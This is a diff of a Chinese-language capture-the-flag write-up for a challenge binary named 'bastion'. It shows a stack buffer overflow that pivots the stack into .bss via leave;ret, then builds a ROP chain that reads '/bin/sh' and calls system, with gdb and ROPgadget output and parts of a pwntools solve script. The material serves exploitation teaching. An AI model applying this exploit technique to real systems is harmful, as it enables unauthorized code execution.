@@ -1,6 +1,6 @@
 # bastion 题解
 
-这题是 ROP，但链子没地方放，得先把栈搬走。
+程序只允许 `whoami` 和 `ls`，但拦截白名单不是重点。`copy_to_stack` 把 0x30 字节拷进 0x20 字节的栈缓冲区，返回地址被覆盖；ROP 链放不进这段栈空间，只能挪到别处执行。
 
 ```
 $ checksec --file=bastion
@@ -12,9 +12,9 @@ $ checksec --file=bastion
     Stripped:   No
 ```
 
-No PIE + No canary，NX 开着，另外是 Full RELRO——GOT 只读，改 GOT 这条路直接没了，只能写 ROP。这题没 strip，`run_command`、`copy_to_stack`、`dispatch` 这些函数名都在。
+二进制没 strip，函数名还在；No PIE 也让地址固定。GOT 是只读的，所以后面把链放进可写的 `cmd`，不碰 GOT。
 
-跑一下：
+启动时显示：
 
 ```
 10.0.3.17  (last login: 2015-08-21)
@@ -23,19 +23,17 @@ No PIE + No canary，NX 开着，另外是 Full RELRO——GOT 只读，改 GOT 
 $
 ```
 
-输 `whoami` 真能执行，输 `cat /flag` 就回一句 `bash: 命令不在白名单内`。
+`whoami` 能执行；直接输入 `cat /flag` 会被拒绝。
 
 ![checksec](images/01-checksec.png)
 
 *图 1：Full RELRO*
 
-`run_command` 自己的栈帧很小，逻辑拆成了一串小函数：
+`run_command` 负责串起几步操作，真正把数据拷出界的是 `copy_to_stack`：
 
 ![run_command](images/02-runcommand-ghidra.png)
 
 *图 2：Ghidra 里 run_command，打印、读入、复制、日志、分发都是独立的函数*
-
-真正出事的是它调用的 `copy_to_stack`。用 gdb 看一眼：
 
 ```
 $ gdb -q ./bastion
@@ -64,7 +62,7 @@ buf[0x20] | saved rbp | saved ret
 0x00~0x20 | 0x20~0x28 | 0x28~0x30
 ```
 
-刚好覆盖到返回地址为止，多一个字节都没有。也就是说栈上最多只能塞一个 `ret`，长链想都别想——后面的内容还留在 `cmd` 里，根本没上栈。
+0x30 字节正好覆盖到返回地址，留给栈上的只有这两个槽；完整链得留在 `cmd` 里。
 
 `leave` 就是 `mov rsp, rbp; pop rbp`。`run_command` 的尾声是 `leave; ret`，saved rbp 和 saved ret 都在我们手里，把这两个槽填成：
 
@@ -73,16 +71,7 @@ saved rbp = cmd + 0x28
 saved ret = leave; ret
 ```
 
-然后：
-
-| 步骤 | 做了什么 | rsp |
-|---|---|---|
-| 第一次 `leave` | `rsp = rbp`，`pop rbp` 拿到 `cmd+0x28` | `&saved_ret` |
-| `ret` | 跳到 `leave; ret` | `&saved_ret+8` |
-| 第二次 `leave` | `rsp = cmd+0x28`，`pop rbp` 吃掉那个 `leave; ret` | `cmd+0x30` |
-| 第二次 `ret` | 跳到 `[cmd+0x30]` | `cmd+0x38` |
-
-第二次 `leave` 的 `mov rsp, rbp` 把栈从 `0x7fff...` 搬到了 `.bss` 的 `cmd+0x28`，后面整条链都在 `cmd` 里就地执行。
+函数尾声第一次执行 `leave; ret` 时，`rbp` 被我们设成 `cmd+0x28`，返回地址则跳到 `leave; ret` gadget。第二次 `leave` 把 `rsp` 设到 `cmd+0x28`，`pop rbp` 消耗这个位置的 qword，随后 `ret` 从 `cmd+0x30` 取出第一个 ROP gadget。到这里，栈就从原来的栈帧挪进 `.bss` 了。
 
 gdb 里断在 `leave`（`b *0x401512`）单步一遍：
 
@@ -101,7 +90,7 @@ after  ret2   rip=0x401186 rsp=0x405078
 
 *图 3：两次 leave，rsp 从栈跳到 0x405070*
 
-地址用 ROPgadget 找：
+剩下的 gadget 地址：
 
 ```
 $ ROPgadget --binary bastion | grep -E 'pop rdi|pop rsi|pop rdx|leave'
@@ -111,7 +100,7 @@ $ ROPgadget --binary bastion | grep -E 'pop rdi|pop rsi|pop rdx|leave'
 0x000000000040118b : pop rsi ; pop r15 ; ret
 ```
 
-`cmd` 和 PLT 的地址可以直接问 gdb：
+`cmd` 和需要调用的 PLT 地址可以在 gdb 里确认：
 
 ```
 pwndbg> p &cmd
@@ -122,13 +111,13 @@ pwndbg> p read
 $3 = {<text variable, no debug info>} 0x401070 <read@plt>
 ```
 
-程序里没有 `/bin/sh`（`strings bastion | grep /bin/sh` 是空的），还得用 `read` 写一个进去，写到 `cmd+0x90`：链只用到 `cmd+0x88`，后面这截空着，而且肯定可写。
+程序里没有 `/bin/sh`（`strings bastion | grep /bin/sh` 没有输出）。链用 `read` 把它写到 `cmd+0x90`；ROP 链到 `cmd+0x88` 结束，这个位置刚好空着。
 
 ![gadget](images/04-gadget.png)
 
 *图 4：gadget 和 leave; ret*
 
-整条链在 `cmd` 里的布局：
+`cmd` 里的数据按这个顺序排：
 
 ```
 0x00-0x20  b'A' * 0x20
@@ -147,13 +136,13 @@ $3 = {<text variable, no debug info>} 0x401070 <read@plt>
 0x80-0x88  system@plt             system(cmd+0x90)
 ```
 
-从 `cmd+0x30` 到 `system` 一共 10 个 qword（0x50 字节），`system` 入口时 `rsp = cmd+0x88`。`cmd` 是 16 字节对齐的，`0x...88 % 16 == 8`，正好符合 ABI，不用额外垫 `ret`。
+`system` 入口时 `rsp` 是 `cmd+0x88`，按 x86-64 ABI 对齐，不用再加一个 `ret`。
 
-`cmd` 在 `0x405040`，它前面 `0x404040`~`0x405040` 是一块 4KB 的日志缓冲。这块不是随便留的：迁移之后 `rsp` 落在 `.bss`，`system` 自己的栈帧要往 `rsp` 下面长（`do_system` 大概 0x3e8），下面如果只有几十字节的可写页，一进去就 SIGSEGV。
+迁移后 `rsp` 落在 `cmd` 附近，`system` 还要在它下面使用一段栈空间。`cmd` 前面是 4KB 日志缓冲（`0x404040`–`0x405040`），足够留给 `system`；如果下面只有几十字节的可写区域，调用就会崩。
 
-链接还加了 `-Wl,-z,now`，所有 PLT 在启动时就绑好，省得懒绑定在 `rsp` 下面再划一块 xsave 区。这也是 checksec 显示 Full RELRO 的原因，不影响利用。
+编译时加了 `-Wl,-z,now`，PLT 在启动时就完成绑定，避免第一次调用时的解析过程占用迁移后的栈空间。
 
-交互上有两次 `read`：一次读 payload，一次是链里的 `read(0, cmd+0x90, 0x10)` 读 `/bin/sh`。
+要分两次发数据：先发 ROP payload；链里的 `read` 到达后，再发 `/bin/sh\x00`。
 
 ```python
 io.send(payload)           # 不带换行
@@ -201,7 +190,7 @@ p.sendline(b'cat /flag')
 print(p.recvall(timeout=3).decode(errors='replace'), end='')
 ```
 
-跑一下：
+运行结果：
 
 ```
 $ python3 solve.py
@@ -211,7 +200,7 @@ bash: 命令不在白名单内
 flag{local_test_flag}
 ```
 
-「命令不在白名单内」是正常的：payload 不是 `whoami` 也不是 `ls`，`strncmp` 失败，打印完这句函数返回，迁移才接手。
+白名单提示仍会出现，因为输入不是 `whoami` 或 `ls`。打印提示后函数返回，覆盖好的返回地址才让控制流进入栈迁移。
 
 ![getshell](images/05-getshell.png)
 
